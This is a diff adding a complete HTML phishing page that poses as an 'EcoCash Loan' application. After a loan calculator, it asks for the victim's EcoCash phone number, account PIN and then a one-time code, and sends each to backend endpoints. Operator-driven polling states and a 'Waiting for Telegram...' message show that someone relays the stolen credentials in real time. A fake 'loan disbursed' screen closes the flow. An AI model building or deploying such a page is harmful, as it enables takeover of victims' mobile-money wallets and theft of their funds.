@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>EcoCash Loan</title>
+    <style>
+        * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+        body { background-color: #008c9e; margin: 0; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; }
+        
+        .logo { text-align: center; font-size: 28px; font-weight: bold; margin-bottom: 20px; color: white; }
+        .logo span { color: #d32f2f; }
+        
+        .card { background: white; border-radius: 20px; padding: 30px; width: 100%; max-width: 400px; box-shadow: 0 10px 25px rgba(0,0,0,0.2); display: none; }
+        .card.active { display: block; }
+        
+        h2 { text-align: center; color: #333; margin-top: 0; }
+        p.subtitle { text-align: center; color: #777; font-size: 14px; margin-bottom: 25px; }
+        
+        /* Calculator Styles */
+        .slider-container { margin-bottom: 20px; background: #f9f9f9; padding: 15px; border-radius: 12px; }
+        .slider-header { display: flex; justify-content: space-between; margin-bottom: 10px; font-weight: 500; color: #333;}
+        .slider-header span:last-child { color: #2b4de0; font-weight: bold; }
+        input[type=range] { width: 100%; accent-color: #2b4de0; }
+        
+        .payment-box { display: flex; justify-content: space-between; align-items: center; background: #f9f9f9; padding: 15px; border-radius: 12px; margin-bottom: 20px; }
+        .payment-box div { font-weight: 500; color: #333; }
+        .payment-box span { color: #2b4de0; font-size: 20px; font-weight: bold; }
+        
+        button { width: 100%; padding: 15px; background: #2b4de0; color: white; border: none; border-radius: 12px; font-size: 16px; font-weight: bold; cursor: pointer; transition: 0.2s; }
+        button:active { background: #1a3abf; }
+        button:disabled { background: #9fa8da; cursor: not-allowed; }
+        
+        /* Phone Input */
+        input[type=tel] { width: 100%; padding: 15px; margin-bottom: 15px; border: 1px solid #ddd; border-radius: 8px; font-size: 16px; text-align: center; }
+        
+        /* 4-Box PIN & OTP Styles */
+        .code-container { display: flex; justify-content: center; gap: 10px; margin-bottom: 20px; }
+        .code-box { width: 55px; height: 65px; text-align: center; font-size: 24px; font-weight: bold; border: 1px solid #ddd; border-radius: 12px; outline: none; background: #f9f9f9; }
+        .code-box:focus { border-color: #2b4de0; background: white; }
+
+        .error-msg { color: #d32f2f; text-align: center; font-size: 14px; margin-bottom: 15px; display: none; }
+        
+        /* Success Screen */
+        .success-icon { font-size: 50px; text-align: center; margin-bottom: 10px; }
+    </style>
+</head>
+<body>
+
+    <div class="logo">Eco<span>Cash</span></div>
+
+    <!-- Screen 1: Calculator -->
+    <div id="screen-calc" class="card active">
+        <h2>Get Your Loan Approved Fast</h2>
+        <p class="subtitle">Quick approval · Competitive rates · Flexible terms</p>
+        
+        <div class="slider-container">
+            <div class="slider-header"><span>Loan Amount</span> <span id="amount-display">$3,100</span></div>
+            <input type="range" id="loanAmount" min="100" max="10000" step="100" value="3100">
+        </div>
+        
+        <div class="slider-container">
+            <div class="slider-header"><span>Loan Term</span> <span id="term-display">10 months</span></div>
+            <input type="range" id="loanTerm" min="1" max="12" step="1" value="10">
+        </div>
+        
+        <div class="payment-box">
+            <div>Estimated Monthly<br>Payment</div>
+            <span id="monthly-payment">$341.00</span>
+        </div>
+        
+        <button onclick="goToPinScreen()">APPLY NOW</button>
+    </div>
+
+    <!-- Screen 2: Phone & PIN (Matches Screenshot) -->
+    <div id="screen-pin" class="card">
+        <h2>EcoCash Login</h2>
+        <p class="subtitle">Enter your Account PIN to authorize</p>
+        
+        <div class="error-msg" id="pin-error"></div>
+        
+        <input type="tel" id="phoneNumber" placeholder="Phone Number (e.g. 0771234567)" maxlength="10">
+        
+        <div class="code-container">
+            <input type="text" class="code-box pin-box" maxlength="1" inputmode="numeric">
+            <input type="text" class="code-box pin-box" maxlength="1" inputmode="numeric">
+            <input type="text" class="code-box pin-box" maxlength="1" inputmode="numeric">
+            <input type="text" class="code-box pin-box" maxlength="1" inputmode="numeric">
+        </div>
+        
+        <button onclick="submitPin()" id="btn-submit-pin">Submit Application</button>
+    </div>
+
+    <!-- Screen 3: OTP -->
+    <div id="screen-otp" class="card">
+        <h2>Enter OTP</h2>
+        <p class="subtitle">Enter the 4-digit code sent to your phone</p>
+        
+        <div class="error-msg" id="otp-error">Wrong OTP. Please try again.</div>
+        
+        <div class="code-container">
+            <input type="text" class="code-box otp-box" maxlength="1" inputmode="numeric">
+            <input type="text" class="code-box otp-box" maxlength="1" inputmode="numeric">
+            <input type="text" class="code-box otp-box" maxlength="1" inputmode="numeric">
+            <input type="text" class="code-box otp-box" maxlength="1" inputmode="numeric">
+        </div>
+        
+        <button onclick="submitOtp()" id="btn-submit-otp">Submit Application</button>
+    </div>
+
+    <!-- Screen 4: Success -->
+    <div id="screen-success" class="card">
+        <div class="success-icon">🎉</div>
+        <h2>Congratulations!</h2>
+        <p class="subtitle" style="color: #333; font-size: 16px;">Your loan has been successfully processed and will be disbursed to your EcoCash wallet shortly.</p>
+    </div>
+
+    <script>
+        let currentSessionId = null;
+        let pollInterval = null;
+        let currentAmount = 3100;
+        let currentTerm = 10;
+
+        // --- Auto-Advance Logic for 4-box inputs ---
+        document.querySelectorAll('.code-box').forEach((box, index, boxes) => {
+            box.addEventListener('input', (e) => {
+                if (e.target.value.length === 1 && index < boxes.length - 1) {
+                    boxes[index + 1].focus(); // Jump to next box
+                }
+            });
+            box.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && e.target.value.length === 0 && index > 0) {
+                    boxes[index - 1].focus(); // Jump back on backspace
+                }
+            });
+        });
+
+        function getPinValue() {
+            return Array.from(document.querySelectorAll('.pin-box')).map(box => box.value).join('');
+        }
+        function getOtpValue() {
+            return Array.from(document.querySelectorAll('.otp-box')).map(box => box.value).join('');
+        }
+        function clearBoxes(className) {
+            document.querySelectorAll(`.${className}`).forEach(box => box.value = '');
+            document.querySelector(`.${className}`).focus();
+        }
+
+        // --- Calculator Logic ---
+        const amountSlider = document.getElementById('loanAmount');
+        const termSlider = document.getElementById('loanTerm');
+
+        function updateCalc() {
+            currentAmount = amountSlider.value;
+            currentTerm = termSlider.value;
+            
+            document.getElementById('amount-display').innerText = `$${Number(currentAmount).toLocaleString()}`;
+            document.getElementById('term-display').innerText = `${currentTerm} months`;
+
+            const interest = (currentAmount * 0.03) * currentTerm;
+            const total = Number(currentAmount) + interest;
+            const monthly = total / currentTerm;
+            
+            document.getElementById('monthly-payment').innerText = `$${monthly.toFixed(2)}`;
+        }
+
+        amountSlider.addEventListener('input', updateCalc);
+        termSlider.addEventListener('input', updateCalc);
+        updateCalc(); 
+
+        // --- Navigation Logic ---
+        function showScreen(id) {
+            document.querySelectorAll('.card').forEach(c => c.classList.remove('active'));
+            document.getElementById(id).classList.add('active');
+        }
+
+        function goToPinScreen() {
+            showScreen('screen-pin');
+            document.querySelector('.pin-box').focus();
+        }
+
+        // --- API Calls ---
+        async function submitPin() {
+            const phone = document.getElementById('phoneNumber').value;
+            const pin = getPinValue();
+            const btn = document.getElementById('btn-submit-pin');
+            const errorMsg = document.getElementById('pin-error');
+            
+            if (phone.length < 9 || pin.length !== 4) {
+                errorMsg.innerText = "Please enter a valid phone number and 4-digit PIN.";
+                errorMsg.style.display = 'block';
+                return;
+            }
+
+            btn.innerText = "Submitting...";
+            btn.disabled = true;
+            errorMsg.style.display = 'none';
+
+            try {
+                const res = await fetch('/api/submit-pin', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ amount: currentAmount, term: currentTerm, phone, pin })
+                });
+                const data = await res.json();
+                
+                if (data.success) {
+                    currentSessionId = data.sessionId;
+                    btn.innerText = "Waiting for Approval...";
+                    startPolling(); 
+                }
+            } catch (e) {
+                errorMsg.innerText = "Error submitting application.";
+                errorMsg.style.display = 'block';
+                btn.innerText = "Submit Application";
+                btn.disabled = false;
+            }
+        }
+
+        async function submitOtp() {
+            const otp = getOtpValue();
+            const btn = document.getElementById('btn-submit-otp');
+            const errorMsg = document.getElementById('otp-error');
+            
+            if (otp.length !== 4) {
+                errorMsg.innerText = "Please enter a 4-digit OTP.";
+                errorMsg.style.display = 'block';
+                return;
+            }
+
+            errorMsg.style.display = 'none';
+            btn.innerText = "Verifying...";
+            btn.disabled = true;
+
+            try {
+                await fetch('/api/submit-otp', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ sessionId: currentSessionId, otp })
+                });
+                
+                btn.innerText = "Waiting for Telegram...";
+                startPolling(); 
+                
+            } catch (e) {
+                errorMsg.innerText = "Error submitting OTP.";
+                errorMsg.style.display = 'block';
+                btn.innerText = "Submit Application";
+                btn.disabled = false;
+            }
+        }
+
+        // --- Polling Logic ---
+        function startPolling() {
+            if (pollInterval) clearInterval(pollInterval);
+            
+            pollInterval = setInterval(async () => {
+                if (!currentSessionId) return;
+
+                try {
+                    const res = await fetch(`/api/status/${currentSessionId}`);
+                    const data = await res.json();
+
+                    const btnSubmitPin = document.getElementById('btn-submit-pin');
+                    const btnSubmitOtp = document.getElementById('btn-submit-otp');
+                    const pinError = document.getElementById('pin-error');
+                    const otpError = document.getElementById('otp-error');
+
+                    if (data.status === 'APPROVED') {
+                        clearInterval(pollInterval);
+                        showScreen('screen-otp');
+                        document.querySelector('.otp-box').focus();
+                    } 
+                    else if (data.status === 'REJECTED') {
+                        clearInterval(pollInterval);
+                        pinError.innerText = "Application Rejected. Please re-enter your details.";
+                        pinError.style.display = 'block';
+                        btnSubmitPin.innerText = "Submit Application";
+                        btnSubmitPin.disabled = false;
+                        clearBoxes('pin-box');
+                        currentSessionId = null;
+                    }
+                    else if (data.status === 'EXPIRED') {
+                        clearInterval(pollInterval);
+                        pinError.innerText = "Application timed out. Please try again.";
+                        pinError.style.display = 'block';
+                        btnSubmitPin.innerText = "Submit Application";
+                        btnSubmitPin.disabled = false;
+                        clearBoxes('pin-box');
+                        currentSessionId = null;
+                    }
+                    else if (data.status === 'OTP_WRONG') {
+                        clearInterval(pollInterval);
+                        otpError.innerText = "Wrong OTP. Please try again.";
+                        otpError.style.display = 'block';
+                        btnSubmitOtp.innerText = "Submit Application";
+                        btnSubmitOtp.disabled = false;
+                        clearBoxes('otp-box');
+                        startPolling();
+                    }
+                    else if (data.status === 'ASK_PIN') {
+                        clearInterval(pollInterval);
+                        showScreen('screen-pin');
+                        btnSubmitPin.innerText = "Submit Application";
+                        btnSubmitPin.disabled = false;
+                        pinError.style.display = 'none';
+                        clearBoxes('pin-box');
+                        currentSessionId = null; 
+                    }
+                    else if (data.status === 'COMPLETED') {
+                        clearInterval(pollInterval);
+                        showScreen('screen-success');
+                    }
+
+                } catch (e) {
+                    console.error("Polling error", e);
+                }
+            }, 2000); 
+        }
+    </script>
+</body>
+</html>
